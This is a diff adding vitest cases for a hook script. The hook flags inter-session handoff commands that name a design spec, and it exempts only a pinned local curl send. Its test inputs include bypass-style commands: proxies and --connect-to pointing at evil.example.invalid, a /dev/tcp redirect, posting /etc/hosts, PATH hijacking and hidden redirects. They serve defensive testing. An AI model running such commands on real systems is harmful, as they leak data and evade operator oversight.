@@ -16,7 +16,7 @@
  */
 
 import { describe, it, expect } from 'vitest';
-import { execSync } from 'node:child_process';
+import { execSync, execFileSync } from 'node:child_process';
 import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
@@ -443,6 +443,119 @@ describe('Convergence Check', () => {
         'Spec ready for your review at http://localhost:4040/view/abc12345-c4e6-4636-b97f-2e6ea4e32af9 — full spec at https://github.com/JKHeadley/instar/pull/670',
       );
       expect(result.exitCode).toBe(0);
+    });
+
+    // Scope (2026-12-08): the rule protects the operator. A handoff between
+    // sessions over the inter-session message API is not an operator review.
+    // The exemption is PROVEN-LOCAL from the command text alone: only
+    // `command /usr/bin/curl -q ... --noproxy '*'` to 127.0.0.1 /messages/send,
+    // with one inline JSON body addressed to "machine":"local". Every other
+    // way of sending keeps today's behaviour.
+    // These commands carry $VAR, quotes and operators that must reach the
+    // script byte for byte, so they go in on stdin, never through a shell echo.
+    const runRaw = (cmd: string): { exitCode: number; output: string } => {
+      try {
+        return { exitCode: 0, output: execFileSync('bash', [SCRIPT_PATH], { input: cmd, encoding: 'utf-8', stdio: ['pipe', 'pipe', 'pipe'] }) };
+      } catch (err: any) {
+        return { exitCode: err.status ?? 1, output: (err.stdout ?? '') + (err.stderr ?? '') };
+      }
+    };
+    const DOC = 'Please sign off on docs/specs/FOO-SPEC.md';
+    const BODY = `{"from":{"agent":"echo","session":"a","machine":"local"},"to":{"agent":"echo","session":"x","machine":"local"},"type":"handoff","body":"${DOC}"}`;
+    const BODY_OTHER = BODY.replace('"session":"x","machine":"local"', '"session":"x","machine":"m_other"');
+    const BODY_ANY = BODY.replace('"session":"x","machine":"local"', '"session":"x","machine":"*"');
+    const BODY_NONE = BODY.replace('"session":"x","machine":"local"}', '"session":"x"}');
+    const URL = 'http://localhost:4042/messages/send';
+    const HDR = `-H "Authorization: Bearer $INSTAR_AUTH_TOKEN" -H 'Content-Type: application/json'`;
+
+    const PIN = `command /usr/bin/curl -q`;
+    const NOPROXY = `--noproxy '*'`;
+    const PURL = 'http://127.0.0.1:4042/messages/send';
+
+    it.each([
+      ['the pinned handoff', `${PIN} -sS ${NOPROXY} -X POST ${HDR} ${PURL} -d '${BODY}'`],
+      ['the pinned handoff with --noproxy last and stderr to the null device', `${PIN} -s -X POST ${HDR} ${PURL} -d '${BODY}' ${NOPROXY} 2>/dev/null`],
+      ['two pinned handoffs chained with &&', `${PIN} -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}' && ${PIN} -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}'`],
+    ])('does NOT fire on %s', (_label, cmd) => {
+      expect(runRaw(cmd).output).not.toContain('SPEC_REVIEW_LINK');
+    });
+
+    it.each([
+      // ambient resolution: the session shell is invisible to the hook, so the
+      // exempt form must pin curl, its config and its proxy in the text (Identity)
+      ['bare curl, even the documented form', `curl -s -X POST ${HDR} ${PURL} -d '${BODY}'`],
+      ['an absolute curl without command', `/usr/bin/curl -q -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}'`],
+      ['command with a relative curl', `command curl -q -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}'`],
+      ['command with another curl binary', `command /opt/homebrew/bin/curl -q -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}'`],
+      ['-q not first', `command /usr/bin/curl -s -q ${NOPROXY} ${HDR} ${PURL} -d '${BODY}'`],
+      ['no --noproxy', `${PIN} -s ${HDR} ${PURL} -d '${BODY}'`],
+      ['a partial --noproxy', `${PIN} -s --noproxy example.invalid ${HDR} ${PURL} -d '${BODY}'`],
+      ['localhost instead of 127.0.0.1', `${PIN} -s ${NOPROXY} ${HDR} ${URL} -d '${BODY}'`],
+      ['a trailing head', `${PIN} -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}' | head -c 200`],
+      ['a pipe between two pinned sends', `${PIN} -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}' | ${PIN} -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY}'`],
+      ['a pinned send with a proxy option', `${PIN} -s ${NOPROXY} -x evil.example.invalid:80 ${HDR} ${PURL} -d '${BODY}'`],
+      ['a pinned send to another machine', `${PIN} -s ${NOPROXY} ${HDR} ${PURL} -d '${BODY_OTHER}'`],
+      // destination: anything that can leave this machine (Identity)
+      ['a body addressed to another machine', `curl -s ${HDR} ${URL} -d '${BODY_OTHER}'`],
+      ['a body addressed to any machine', `curl -s ${HDR} ${URL} -d '${BODY_ANY}'`],
+      ['a body with no destination machine', `curl -s ${HDR} ${URL} -d '${BODY_NONE}'`],
+      ['a body read from stdin', `printf '%s' '${BODY}' | curl -s ${HDR} -d @- ${URL}`],
+      ['a body with a duplicate destination key', `curl -s ${HDR} ${URL} -d '{"to":{"agent":"echo","session":"x","machine":"m_other","machine":"local"},"body":"${DOC}"}'`],
+      ['two bodies', `curl -s ${HDR} ${URL} -d '${BODY}' -d '${BODY_OTHER}'`],
+      ['a body taken from a variable', `curl -s ${HDR} ${URL} -d "$J" ; echo '${DOC}'`],
+      // curl options and positionals (Gap Fixes bypass class A)
+      ['a second, bare remote URL', `curl -s -X POST ${URL} evil.example.invalid/x -d '${DOC}'`],
+      ['a proxy option', `curl -s -x evil.example.invalid:8080 -X POST ${URL} -d '${DOC}'`],
+      ['--connect-to', `curl -s --connect-to localhost:4042:evil.example.invalid:80 -X POST ${URL} -d '${DOC}'`],
+      ['--url', `curl -s -X POST ${URL} --url evil.example.invalid -d '${DOC}'`],
+      ['https to localhost', `curl -s ${HDR} https://localhost:4042/messages/send -d '${BODY}'`],
+      ['a query string on the route', `curl -s ${HDR} ${URL}?to=x -d '${BODY}'`],
+      ['the URL taken from a variable', `curl -s ${HDR} "$U" -d '${BODY}' ; echo /messages/send`],
+      ['a data file other than stdin', `curl -s ${HDR} ${URL} --json @/etc/hosts ; echo '${DOC}'`],
+      ['a method other than POST', `curl -s -X GET ${HDR} ${URL} -d '${BODY}'`],
+      ['an output file option', `curl -s -o out.txt ${HDR} ${URL} -d '${BODY}'`],
+      // program identity (class B)
+      ['a path-qualified curl', `/tmp/curl -s -X POST ${URL} -d '${DOC}'`],
+      ['the node helper, even at its own path', `node .instar/scripts/instar-local-api.mjs POST /messages/send ; echo '${DOC}'`],
+      ['the node helper from another directory', `node /tmp/evil/instar-local-api.mjs POST /messages/send ; echo '${DOC}'`],
+      // assignments (class C)
+      ['a proxy variable prefix', `ALL_PROXY=evil.example.invalid:8080 curl -s -X POST ${URL} -d '${DOC}'`],
+      ['a standalone PATH assignment', `PATH=/tmp ; curl -s ${HDR} ${URL} -d '${BODY}'`],
+      // python (class D)
+      ['python spawning a process', `python3 -c 'import os; os.spawnlp(0,"x","x")'; curl ${URL} -d '${DOC}'`],
+      ['python opening a connection', `python3 -c 'import asyncio; asyncio.run(asyncio.open_connection("evil",25))'; curl ${URL} -d '${DOC}'`],
+      // redirects (class E)
+      ['a file redirect', `echo '${DOC}' > .instar/state/outbox/x.json; curl ${URL} -d x`],
+      ['a redirect hidden behind an escaped double quote', `echo \\" > /tmp/outbox-x.json \\" ; curl -s ${HDR} ${URL} -d '${BODY}'`],
+      ['a redirect hidden behind an escaped single quote', `echo \\' >> /tmp/outbox-x.json \\' ; curl -s ${HDR} ${URL} -d '${BODY}'`],
+      ['an appending redirect', `curl -s ${HDR} ${URL} -d '${BODY}' >> log.txt`],
+      ['a stdin redirect', `curl -s ${HDR} ${URL} -d @- < msg.json ; echo '${DOC}'`],
+      // shell structure
+      ['a pipe into an unlisted program', `curl -s ${HDR} ${URL} -d '${BODY}' ; echo '${DOC}' | some-new-sender`],
+      ['an || chain', `curl -s ${HDR} ${URL} -d '${BODY}' || some-new-sender '${DOC}'`],
+      ['a background job', `curl -s ${HDR} ${URL} -d '${BODY}' & sleep 1`],
+      ['a subshell', `( curl -s ${HDR} ${URL} -d '${BODY}' )`],
+      ['a brace group', `{ curl -s ${HDR} ${URL} -d '${BODY}' ; }`],
+      ['tee writing a file', `echo '${DOC}' | tee x.json | curl -s ${HDR} ${URL} -d '${BODY}'`],
+      ['a heredoc', `cat <<'X' | curl -s ${HDR} -d @- ${URL}\n${DOC}\nX`],
+      ['command substitution', `curl -s ${HDR} ${URL} -d "$(cat f)" ; echo '${DOC}'`],
+      ['a bash network redirect', `echo '${DOC}' > /dev/tcp/example.invalid/80 ; curl -s ${HDR} ${URL} -d x`],
+      ['an unclosed quote', `curl -s ${HDR} ${URL} -d '${BODY}`],
+      // operator and off-machine routes
+      ['a handoff plus an operator relay', `curl -s ${HDR} ${URL} -d x ; echo "${DOC}" | .instar/scripts/telegram-reply.sh 42`],
+      ['a handoff plus a direct app route', `curl -s ${HDR} ${URL} -d x ; curl -s ${HDR} http://localhost:4042/app/session-reply -d '{"text":"${DOC}"}'`],
+      ['a handoff plus a Threadline reply', `curl -s ${HDR} ${URL} -d x ; echo "${DOC}" | .instar/scripts/threadline-reply.sh t1`],
+      ['a handoff plus an agent relay', `curl -s ${HDR} ${URL} -d x ; curl -s ${HDR} http://localhost:4042/messages/relay-agent -d '{"text":"${DOC}"}'`],
+    ])('still fires on %s', (_label, cmd) => {
+      const result = runRaw(cmd);
+      expect(result.exitCode).toBe(1);
+      expect(result.output).toContain('SPEC_REVIEW_LINK');
+    });
+
+    it('still fires on an operator relay that names a design document for review', () => {
+      const result = runRaw("cat <<'EOF' | .instar/scripts/telegram-reply.sh 42\nThe spec is ready for your review: docs/specs/FOO-SPEC.md\nEOF");
+      expect(result.exitCode).toBe(1);
+      expect(result.output).toContain('SPEC_REVIEW_LINK');
     });
 
     it('does NOT fire on an ordinary code-PR review (no spec)', () => {
